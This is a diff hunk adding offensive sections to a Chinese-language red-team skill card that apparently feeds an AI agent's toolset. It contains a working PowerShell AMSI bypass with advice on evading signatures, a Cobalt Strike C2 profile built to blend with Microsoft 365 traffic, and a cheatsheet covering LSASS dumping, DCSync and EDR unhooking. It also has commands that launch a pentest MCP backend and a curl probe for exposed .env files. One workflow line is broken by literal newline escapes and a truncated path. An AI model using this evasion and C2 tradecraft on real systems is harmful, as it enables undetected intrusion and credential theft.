@@ -141,6 +141,124 @@ redteam_session_check                            # 实测所有马与隧道连�
 redteam_sessions                                 # 对照 RESUME 的在册入口，离线项标 down 再重建
 ```
 
+### 补充：offensive-advanced-redteam 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-advanced-redteam/SKILL.md`（27594 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Evasion Techniques**
+
+```powershell
+# AMSI bypass via memory patching (patches AmsiScanBuffer to return clean result)
+# This is a well-known technique; modify the pattern to avoid static signatures
+$a = [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
+$f = $a.GetField('amsiInitFailed','NonPublic,Static')
+$f.SetValue($null,$true)
+
+# Alternative: patch the AmsiScanBuffer function directly
+# Locate amsi.dll in memory and overwrite the scan function entry point
+# with a RET instruction (0xC3) so it returns immediately
+```
+
+**C2 Tradecraft**
+
+```text
+# Cobalt Strike malleable C2 profile excerpt - Microsoft 365 blend
+set sleeptime "60000";
+set jitter    "37";
+set useragent "Microsoft Office/16.0 (Windows NT 10.0; Microsoft Outlook 16.0)";
+set host_stage "false";
+
+https-certificate {
+    set keystore "c2.store";
+    set password "changeit";
+}
+
+http-get {
+    set uri "/api/v2.0/me/messages";
+    client {
+```
+
+**Engagement Cheatsheet**
+
+```text
+PHASE               KEY ACTIONS                                    ATT&CK TACTIC
+-----------------------------------------------------------------------------------
+Planning            Scope, ROE, deconfliction, legal auth          --
+Infrastructure      Domain aging, VPS, redirectors, TLS            TA0042
+Initial Access      Phishing, exploitation, physical               TA0001
+Execution           Loader -> minimal implant -> full C2           TA0002
+Persistence         Registry, scheduled tasks, DLL hijack          TA0003
+Priv Escalation     Token manipulation, UAC bypass, kerberoast     TA0004
+Defense Evasion     AMSI bypass, ETW patch, unhook, LOLBins        TA0005
+Credential Access   LSASS dump, kerberoast, DCSync                 TA0006
+Discovery           AD enumeration, network scanning               TA0007
+Lateral Movement    WinRM, SMB, DCOM, RDP hijack                   TA0008
+```
+
+### 补充：pentest-tools 的可执行细节
+
+> 源卡 `hermes-skills/security/pentest-tools/SKILL.md`（19377 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**MCP 后端选择**
+
+```bash
+# 拉取并运行
+docker pull ramkansal/pentestmcp
+docker run -d -p 8080:8080 ramkansal/pentestmcp
+
+# 或本地构建
+git clone https://github.com/ramkansal/pentestmcp.git
+cd pentestmcp
+docker build -t pentestmcp .
+docker run -d -p 8080:8080 pentestmcp
+```
+
+**工作流**
+
+```text
+1. 信息收集
+ - Nmap 端口扫描 → 确认开放服务
+ - Subfinder 子域名枚举 → 扩大攻击面
+ - httpx 存活检测 → 过滤有效目标
+
+2. SPA 前端分析
+ - Vue.js/React 目标:\n - 下载 JS Bundle, 提取 API 路由和网关地址\n - 搜索 `baseURL` 配置项定位真实 API 路径（常见于 Vite 构建产物）\n - 提取 axios 调用中的完整 API 端点列表\n - 提取验证码 API / RSA 公钥 / 登录流程\n - 提取所有关联域名和 WebSocket 端点\n - 详见 references/vue-spa-springbo
+ - AngularJS 目标:
+ - 从 index.html 识别 Angular controller 和 service 文件路径
+ - 提取 login controller + AuthenticationService JS
+ - 识别认证机制(自定义header GET/POST JSON/form-urlencoded)
+ - 分析凭证编码($base64, CryptoJS, btoa)
+ - 检查 401 错误响应用户枚举 + 角色/UUID泄露
+```
+
+**注意事项**
+
+```bash
+# 不要只看状态码
+content=$(curl -sk target/.env 2>/dev/null)
+if echo "$content" | grep -qi "404"; then echo "假阳性"; fi
+```
+
+### 补充：pentest-web-assess-pipeline 的可执行细节
+
+> 源卡 `hermes-skills/security/pentest-web-assess-pipeline/SKILL.md`（18654 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**数据目录（工作目录下 `pentest-data/`）**
+
+```bash
+pentest-data/
+├── index.json                                  项目清单（根级）
+└── {project-id}/
+    ├── config.json  state.json  sessions.json
+    ├── pages.jsonl  js.jsonl  business-chains.jsonl  threats.jsonl
+    ├── url-inventory.json  mining-scope.json  url-static-params.json  retest-list.json  bypass-list.json  vuln-reports.json
+    ├── pages-html/{PAGExxxx}.html  js-files/  permission-matrix/{URLxxxxx}.json
+    ├── reports/{vuln_id}.md  vuln-matrix/{URLxxxxx}.json  url-context/{URLxxxxx}.json
+    ├── report/{id}-report-{YYYYMMDD}.{md,html,docx}   汇总评估报告（阶段五产出）
+    ├── proxy-logs/  (url_index.jsonl / requests/ / params/ …)
+    └── tmp/                                         过程临时脚本/payload/中间产物
+```
+
 ## 四、升级路径表
 
 | 拿到什么 | 下一步 | 交给谁 |
